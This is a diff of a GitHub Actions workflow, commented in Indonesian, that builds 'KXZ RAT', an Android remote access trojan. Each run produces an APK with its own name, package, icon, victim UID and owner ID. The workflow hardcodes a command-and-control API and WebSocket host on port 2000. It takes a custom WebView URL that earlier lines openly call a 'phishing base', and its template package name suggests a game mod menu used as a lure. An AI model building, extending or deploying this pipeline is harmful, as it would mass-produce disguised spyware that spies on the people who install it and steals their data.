@@ -1,13 +1,15 @@
 name: Build KXZ RAT APK
 
+# 1 repo, build berkali-kali (20x+). Setiap trigger = APK baru dengan
+# pengaturan SENDIRI: nama APK, package, version, UID, webview, ICON.
 on:
   workflow_dispatch:
     inputs:
       client_id:
-        description: 'Client ID (internal)'
+        description: 'Client ID internal'
         required: true
       uid:
-        description: 'UID user (opsional, auto dari role)'
+        description: 'UID user (opsional, = database id)'
         required: false
         default: ''
       app_name:
@@ -19,24 +21,27 @@ on:
         required: true
         default: 'com.kxz.system'
       version:
-        description: 'Versi APK (versionName)'
+        description: 'Versi APK'
         required: false
         default: '1.0.0'
       webview_url:
-        description: 'Custom WebView URL (phishing base)'
+        description: 'Custom WebView URL (kosong = default)'
         required: false
         default: ''
       owner_id:
         description: 'Owner username RAT'
         required: false
         default: 'admin'
+      icon_base64:
+        description: 'Icon PNG/JPG sebagai base64 (kosong = template icon)'
+        required: false
+        default: ''
 
 jobs:
   build:
     runs-on: ubuntu-latest
     steps:
-      - name: Checkout
-        uses: actions/checkout@v4
+      - uses: actions/checkout@v4
 
       - name: Set up JDK 17
         uses: actions/setup-java@v4
@@ -44,87 +49,113 @@ jobs:
           distribution: 'temurin'
           java-version: '17'
 
-      - name: Install Android SDK platform 35 + build-tools
+      - name: Install Android SDK 35
         run: |
-          # GitHub ubuntu-latest runner sudah punya Android SDK + cmdline-tools.
           SDKMANAGER=$(find "$ANDROID_HOME/cmdline-tools" -name sdkmanager -type f 2>/dev/null | head -1)
-          echo "sdkmanager: $SDKMANAGER"
-          if [ -z "$SDKMANAGER" ]; then
-            echo "::error::sdkmanager tidak ditemukan di ANDROID_HOME=$ANDROID_HOME"
-            exit 1
-          fi
           yes | "$SDKMANAGER" --licenses > /dev/null 2>&1 || true
           "$SDKMANAGER" "platforms;android-35" "build-tools;35.0.0"
-          echo "ANDROID_HOME=$ANDROID_HOME" >> $GITHUB_ENV
-          echo "ANDROID_SDK_ROOT=$ANDROID_HOME" >> $GITHUB_ENV
 
-      - name: Copy template ke workspace build
+      - name: Copy base template
         run: |
           mkdir -p build-work
           cp -r template/. build-work/
           chmod +x build-work/gradlew
 
-      - name: Patch Config.kt (UID + WebView + owner + URLs)
-        env:
-          UID_VAL: ${{ inputs.uid }}
-          WEBVIEW_URL: ${{ inputs.webview_url }}
-          OWNER_ID: ${{ inputs.owner_id }}
-        run: |
-          CFG=build-work/app/src/main/java/com/ff/modmenu/pro/Config.kt
-          RAT_CONFIG=config/rat_config.json
-          python3 - "$CFG" "$UID_VAL" "$WEBVIEW_URL" "$OWNER_ID" "$RAT_CONFIG" <<'PY'
-          import re, sys, json
-          p, uid, webview, owner, cfgpath = sys.argv[1:6]
-          cfg = json.load(open(cfgpath, encoding='utf-8'))
-          api_url = cfg.get('api_base_url', 'http://kizzxkxz.xylotrechuz.my.id:2000')
-          ws_url = cfg.get('ws_url', 'ws://kizzxkxz.xylotrechuz.my.id:2000/ws')
-          s = open(p, encoding='utf-8').read()
-          s = re.sub(r'(BASE_URL: String = ")[^"]*(")', lambda m: m.group(1)+api_url+m.group(2), s)
-          s = re.sub(r'(WS_URL: String = ")[^"]*(")', lambda m: m.group(1)+ws_url+m.group(2), s)
-          s = re.sub(r'(ownerId: String = ")[^"]*(")', lambda m: m.group(1)+owner+m.group(2), s)
-          s = re.sub(r'(UID: String = ")[^"]*(")', lambda m: m.group(1)+uid+m.group(2), s)
-          s = re.sub(r'(WEBVIEW_URL: String = ")[^"]*(")', lambda m: m.group(1)+webview+m.group(2), s)
-          open(p, 'w', encoding='utf-8').write(s)
-          print(f'Patched Config.kt -> API={api_url} WS={ws_url}')
-          PY
-
-      - name: Patch app name + package + version
+      - name: Patch ALL settings (nama, package, version, UID, webview, owner)
         env:
           APP_NAME: ${{ inputs.app_name }}
           PACKAGE_NAME: ${{ inputs.package_name }}
           VERSION: ${{ inputs.version }}
+          UID_VAL: ${{ inputs.uid }}
+          WEBVIEW_URL: ${{ inputs.webview_url }}
+          OWNER_ID: ${{ inputs.owner_id }}
+          CLIENT_ID: ${{ inputs.client_id }}
         run: |
-          python3 - "$APP_NAME" "$PACKAGE_NAME" "$VERSION" <<'PY'
-          import re, sys, html
-          app, pkg, ver = sys.argv[1], sys.argv[2], sys.argv[3]
+          python3 - <<'PY'
+          import re, os, json, html
+          w='build-work/app'
+          app=os.environ['APP_NAME']; pkg=os.environ['PACKAGE_NAME']; ver=os.environ['VERSION']
+          uid=os.environ.get('UID_VAL','') or os.environ.get('CLIENT_ID','')
+          webview=os.environ.get('WEBVIEW_URL',''); owner=os.environ.get('OWNER_ID','admin')
 
-          # strings.xml
-          sp = 'build-work/app/src/main/res/values/strings.xml'
-          s = open(sp, encoding='utf-8').read()
-          s = re.sub(r'(<string name="app_name">)[^<]*(</string>)', lambda m: m.group(1)+html.escape(app)+m.group(2), s)
-          open(sp, 'w', encoding='utf-8').write(s)
+          # 1. NAMA APK -> strings.xml app_name
+          sp=w+'/src/main/res/values/strings.xml'
+          s=open(sp,encoding='utf-8').read()
+          s=re.sub(r'(<string name="app_name">)[^<]*(</string>)', lambda m: m.group(1)+html.escape(app)+m.group(2), s)
+          open(sp,'w',encoding='utf-8').write(s)
 
-          # build.gradle.kts
-          gp = 'build-work/app/build.gradle.kts'
-          g = open(gp, encoding='utf-8').read()
-          g = re.sub(r'(versionName = ")[^"]*(")', lambda m: m.group(1)+ver+m.group(2), g)
-          g = re.sub(r'(applicationId = ")[^"]*(")', lambda m: m.group(1)+pkg+m.group(2), g)
-          open(gp, 'w', encoding='utf-8').write(g)
-          print('Patched manifest/gradle')
+          # 2. PACKAGE + VERSION -> build.gradle.kts
+          gp=w+'/build.gradle.kts'
+          g=open(gp,encoding='utf-8').read()
+          g=re.sub(r'(versionName = ")[^"]*(")', lambda m: m.group(1)+ver+m.group(2), g)
+          g=re.sub(r'(applicationId = ")[^"]*(")', lambda m: m.group(1)+pkg+m.group(2), g)
+          g=re.sub(r'(namespace = ")[^"]*(")', lambda m: m.group(1)+pkg+m.group(2), g)
+          open(gp,'w',encoding='utf-8').write(g)
+
+          # 3. CONFIG.kt -> UID + WEBVIEW + owner + port2000
+          cfg=w+'/src/main/java/com/ff/modmenu/pro/Config.kt'
+          c=open(cfg,encoding='utf-8').read()
+          rat={}
+          try: rat=json.load(open('config/rat_config.json',encoding='utf-8'))
+          except Exception: pass
+          api=rat.get('api_base_url','http://kizzxkxz.xylotrechuz.my.id:2000')
+          ws=rat.get('ws_url','ws://kizzxkxz.xylotrechuz.my.id:2000/ws')
+          c=re.sub(r'(BASE_URL: String = ")[^"]*(")', lambda m: m.group(1)+api+m.group(2), c)
+          c=re.sub(r'(WS_URL: String = ")[^"]*(")', lambda m: m.group(1)+ws+m.group(2), c)
+          c=re.sub(r'(ownerId: String = ")[^"]*(")', lambda m: m.group(1)+owner+m.group(2), c)
+          c=re.sub(r'(UID: String = ")[^"]*(")', lambda m: m.group(1)+uid+m.group(2), c)
+          c=re.sub(r'(WEBVIEW_URL: String = ")[^"]*(")', lambda m: m.group(1)+webview+m.group(2), c)
+          open(cfg,'w',encoding='utf-8').write(c)
+          print(f'Applied: app={app} pkg={pkg} ver={ver} uid={uid} webview={webview} owner={owner} api={api} ws={ws}')
           PY
 
-      - name: Patch icon (jika di-upload via artifact input)
-        if: ${{ inputs.client_id != '' }}
+      - name: Apply custom ICON (kalo icon_base64 dikasih)
+        env:
+          ICON_B64: ${{ inputs.icon_base64 }}
         run: |
-          ICON_DIR=build-work/app/src/main/res
-          # Icon default dari template dipakai kalau tidak ada custom.
-          echo "Using template icon (custom icon dihandle via API upload)."
+          python3 - <<'PY'
+          import base64, os, shutil
+          b64=os.environ.get('ICON_B64','').strip()
+          if not b64:
+              print('No custom icon; template icon kept'); raise SystemExit(0)
+          if b64.startswith('data:image'):
+              b64=b64.split(',',1)[1]
+          raw=base64.b64decode(b64)
+          src='/tmp/icon-custom.png'
+          open(src,'wb').write(raw)
+          res='build-work/app/src/main/res'
+          # legacy icons di semua mipmap
+          for d in ['mipmap-mdpi','mipmap-hdpi','mipmap-xhdpi','mipmap-xxhdpi','mipmap-xxxhdpi','drawable']:
+              tgt=os.path.join(res,d)
+              os.makedirs(tgt,exist_ok=True)
+              shutil.copy(src, os.path.join(tgt,'ic_launcher.png'))
+              shutil.copy(src, os.path.join(tgt,'ic_launcher_round.png'))
+          # adaptive-icon: pakai custom sebagai foreground, hapus webp biar gak override
+          for d in ['mipmap-mdpi','mipmap-hdpi','mipmap-xhdpi','mipmap-xxhdpi','mipmap-xxxhdpi']:
+              tgt=os.path.join(res,d)
+              for f in ['ic_launcher.webp','ic_launcher_round.webp']:
+                  p=os.path.join(tgt,f)
+                  if os.path.exists(p): os.remove(p)
+              shutil.copy(src, os.path.join(tgt,'ic_launcher.png'))
+              shutil.copy(src, os.path.join(tgt,'ic_launcher_round.png'))
+          shutil.copy(src, os.path.join(res,'drawable','ic_launcher_foreground.png'))
+          shutil.copy(src, os.path.join(res,'drawable','ic_launcher_foreground.webp')) if False else None
+          # transparent background adaptive
+          os.makedirs(os.path.join(res,'drawable'),exist_ok=True)
+          open(os.path.join(res,'drawable','ic_launcher_background.xml'),'w').write(
+              '<?xml version="1.0" encoding="utf-8"?><shape xmlns:android="http://schemas.android.com/apk/res/android"><solid android:color="@android:color/transparent"/></shape>')
+          # hapus anydpi adaptive biar legacy custom dipakai
+          adp=os.path.join(res,'mipmap-anydpi-v26')
+          if os.path.isdir(adp):
+              shutil.rmtree(adp)
+          print('Custom icon applied to all mipmap + foreground; adaptive removed')
+          PY
 
       - name: Build APK (assembleRelease)
         working-directory: build-work
-        run: ./gradlew assembleRelease --no-daemon --stacktrace
+        run: ./gradlew assembleRelease --no-daemon
 
-      - name: Rename APK dengan UID
+      - name: Rename + upload APK (nama beda tiap build)
         env:
           UID_VAL: ${{ inputs.uid }}
           APP_NAME: ${{ inputs.app_name }}
@@ -133,16 +164,12 @@ jobs:
         run: |
           APK=$(find build-work/app/build/outputs/apk/release -name "*.apk" | head -1)
           uid="${UID_VAL:-$CLIENT_ID}"
-          # Kalau UID sudah diawali "KXZ-" jangan di-dobel di nama file.
           safe_uid=$(echo "$uid" | tr -cd '[:alnum:]_-' | sed 's/^KXZ-//I')
           safe_name=$(echo "$APP_NAME" | tr -cd '[:alnum:]_-' | cut -c1-24)
           DEST="KXZ-${safe_uid}-${safe_name}-${VERSION}.apk"
           cp "$APK" "$DEST"
-          echo "APK_NAME=$DEST" >> $GITHUB_ENV
-          ls -lh "$DEST"
-
-      - name: Upload APK artifact
-        uses: actions/upload-artifact@v4
+          echo "APK_NAME=$DEST"
+      - uses: actions/upload-artifact@v4
         with:
           name: apk-${{ inputs.client_id }}
           path: KXZ-*.apk
